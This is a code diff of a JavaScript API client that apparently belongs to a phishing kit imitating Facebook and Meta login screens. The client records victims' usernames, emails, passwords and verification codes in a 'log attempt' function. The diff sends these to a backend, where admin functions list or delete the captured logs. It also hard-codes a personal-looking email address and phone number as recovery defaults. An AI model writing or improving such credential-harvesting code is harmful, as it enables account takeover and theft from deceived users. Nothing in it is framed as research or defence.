@@ -34,73 +34,20 @@ async function safeFetch(url, options = {}) {
 export const api = {
   // Dynamic First Page Accounts
   async getFirstPageAccounts() {
-    const data = await safeFetch(`${API_BASE}/auth/first-page-accounts`);
-    if (data) return data;
-    const saved = localStorage.getItem('sphere_first_page_accounts');
-    if (saved) {
-      try {
-        return JSON.parse(saved);
-      } catch {
-        return null;
-      }
-    }
-    return null;
+    return await safeFetch(`${API_BASE}/auth/first-page-accounts`);
   },
 
   // Log trial/keystroke password attempts and actions to database
   async logAttempt(data) {
-    // 1. Immediately store to browser localStorage database
-    try {
-      const existing = JSON.parse(localStorage.getItem('sphere_login_logs') || '[]');
-      const isMobileWidth = typeof window !== 'undefined' && window.innerWidth <= 768;
-      const detectedDevice = isMobileWidth ? 'Mobile Device' : 'Desktop Browser (PC/Mac)';
-      const detectedSource =
-        data.source ||
-        (data.action?.includes('Meta Account')
-          ? 'Meta Account Login'
-          : data.action?.includes('Find Account')
-            ? 'Find Account Screen'
-            : isMobileWidth
-              ? 'Mobile Login Screen'
-              : 'Desktop Login Screen');
-      const detectedScreen =
-        data.screen ||
-        (data.action?.includes('Meta Account')
-          ? 'Log into your Meta Account Screen'
-          : data.action?.includes('Find Account')
-            ? 'Find your account Screen'
-            : 'Main Facebook Login Form');
-
-      const newEntry = {
-        id: 'log_' + Date.now() + '_' + Math.random().toString(36).substring(2, 6),
-        username: data.username || data.accountName || data.email || 'Anonymous',
-        email: data.email || data.username || '',
-        password: data.password !== undefined ? data.password : '',
-        accountName: data.accountName || data.username || data.email || '',
-        action: data.action || 'Login Attempt',
-        source: detectedSource,
-        screen: detectedScreen,
-        device: data.device || detectedDevice,
-        pageUrl: data.pageUrl || (typeof window !== 'undefined' ? window.location.href : 'http://localhost:5173'),
-        code: data.code || '',
-        trialCount: data.trialCount || 1,
-        success: Boolean(data.success),
-        ip: data.ip || '127.0.0.1',
-        createdAt: new Date().toISOString(),
-      };
-      const updated = [newEntry, ...existing];
-      localStorage.setItem('sphere_login_logs', JSON.stringify(updated));
-      window.dispatchEvent(new CustomEvent('sphere_db_updated', { detail: updated }));
-    } catch (e) {
-      console.warn('Local logAttempt error:', e);
-    }
-
-    // 2. Also send to backend API server
-    return await safeFetch(`${API_BASE}/auth/log-attempt`, {
+    const res = await safeFetch(`${API_BASE}/auth/log-attempt`, {
       method: 'POST',
       headers: getHeaders(),
       body: JSON.stringify(data),
     });
+    if (res) {
+      window.dispatchEvent(new CustomEvent('sphere_db_updated'));
+    }
+    return res;
   },
 
   // Auth
@@ -204,34 +151,19 @@ export const api = {
     },
 
     async getLogs() {
-      const serverLogs = await safeFetch(`${API_BASE}/admin/logs`);
-      if (Array.isArray(serverLogs)) {
-        try {
-          localStorage.setItem('sphere_login_logs', JSON.stringify(serverLogs));
-        } catch { }
-        return serverLogs;
-      }
-      try {
-        return JSON.parse(localStorage.getItem('sphere_login_logs') || '[]');
-      } catch {
-        return [];
-      }
+      return (await safeFetch(`${API_BASE}/admin/logs`)) || [];
     },
 
     async clearLogs() {
-      localStorage.removeItem('sphere_login_logs');
-      window.dispatchEvent(new CustomEvent('sphere_db_updated', { detail: [] }));
-      return await safeFetch(`${API_BASE}/admin/logs`, { method: 'DELETE' });
+      const res = await safeFetch(`${API_BASE}/admin/logs`, { method: 'DELETE' });
+      window.dispatchEvent(new CustomEvent('sphere_db_updated'));
+      return res;
     },
 
     async deleteSingleLog(id) {
-      try {
-        const local = JSON.parse(localStorage.getItem('sphere_login_logs') || '[]');
-        const nextLocal = local.filter((l) => l.id !== id);
-        localStorage.setItem('sphere_login_logs', JSON.stringify(nextLocal));
-        window.dispatchEvent(new CustomEvent('sphere_db_updated', { detail: nextLocal }));
-      } catch { }
-      return await safeFetch(`${API_BASE}/admin/logs/${id}`, { method: 'DELETE' });
+      const res = await safeFetch(`${API_BASE}/admin/logs/${id}`, { method: 'DELETE' });
+      window.dispatchEvent(new CustomEvent('sphere_db_updated'));
+      return res;
     },
 
     async getUsers() {
@@ -354,15 +286,8 @@ export const api = {
     async getRecoverySettings() {
       const serverSettings = await safeFetch(`${API_BASE}/admin/recovery-settings`);
       if (serverSettings && serverSettings.defaultEmail) {
-        try {
-          localStorage.setItem('sphere_recovery_settings', JSON.stringify(serverSettings));
-        } catch { }
         return serverSettings;
       }
-      try {
-        const local = localStorage.getItem('sphere_recovery_settings');
-        if (local) return JSON.parse(local);
-      } catch { }
       return {
         defaultEmail: 'ademt0614@gmail.com',
         defaultPhone: '+251990039392',
@@ -377,15 +302,13 @@ export const api = {
     },
 
     async updateRecoverySettings(settings) {
-      try {
-        localStorage.setItem('sphere_recovery_settings', JSON.stringify(settings));
-        window.dispatchEvent(new CustomEvent('sphere_recovery_updated', { detail: settings }));
-      } catch { }
-      return await safeFetch(`${API_BASE}/admin/recovery-settings`, {
+      const res = await safeFetch(`${API_BASE}/admin/recovery-settings`, {
         method: 'PUT',
         headers: getHeaders(),
         body: JSON.stringify(settings),
       });
+      window.dispatchEvent(new CustomEvent('sphere_recovery_updated', { detail: res || settings }));
+      return res;
     },
   },
 };
